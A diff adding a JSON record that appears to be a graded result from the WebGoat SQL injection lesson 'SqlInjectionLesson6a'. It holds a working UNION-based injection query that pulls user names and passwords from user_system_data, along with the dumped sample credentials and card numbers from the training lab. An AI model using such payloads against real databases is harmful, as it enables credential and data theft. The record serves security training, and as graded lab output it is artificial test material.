@@ -1,0 +1,9 @@
+{
+  "assignment" : "SqlInjectionLesson6a",
+  "attemptWasMade" : true,
+  "feedback" : "You have succeeded: <p>USERID, FIRST_NAME, LAST_NAME, CC_NUMBER, CC_TYPE, COOKIE, LOGIN_COUNT, <br \\/>101, jsnow, passwd1, , , , 101, <br \\/>102, John, Smith, 2435600002222, MC,  , 0, <br \\/>102, John, Smith, 4352209902222, AMEX,  , 0, <br \\/>102, jdoe, passwd2, , , , 102, <br \\/>103, jplane, passwd3, , , , 103, <br \\/>104, jeff, jeff, , , , 104, <br \\/>105, dave, passW0rD, , , , 105, <br \\/><\\/p>Well done! Can you also figure out a solution, by appending a new SQL Statement?",
+  "feedbackArgs" : null,
+  "lessonCompleted" : true,
+  "output" : " Your query was: SELECT * FROM user_data WHERE last_name = 'Smith' union select userid,user_name,password,cookie,cookie,cookie,userid from user_system_data -- '",
+  "outputArgs" : null
+}
